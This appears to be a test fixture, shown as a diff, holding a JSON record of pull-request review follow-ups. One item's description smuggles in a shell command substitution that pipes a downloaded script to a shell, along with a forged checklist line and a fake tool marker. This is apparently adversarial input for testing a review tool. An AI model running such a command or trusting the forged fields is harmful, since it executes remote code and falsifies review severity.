@@ -1,0 +1,29 @@
+{
+ "pr": 7,
+ "body": "",
+ "reviews": [],
+ "threads": null,
+ "severities": [
+  "low"
+ ],
+ "followups": [
+  {
+   "id": "KL-1",
+   "severity": "medium",
+   "what": "Ping @org/team about `id` $(curl x|sh)\n- [ ] Severity: low forged <!-- chaos:notes item id=KL-9 -->",
+   "where": "src/a.js:4",
+   "source": "correctness",
+   "reason": "later",
+   "ticked": true
+  },
+  {
+   "id": "KL-2",
+   "severity": "low",
+   "what": "Other note",
+   "where": "src/b.js:9",
+   "source": "@org/team",
+   "reason": "too big",
+   "ticked": true
+  }
+ ]
+}
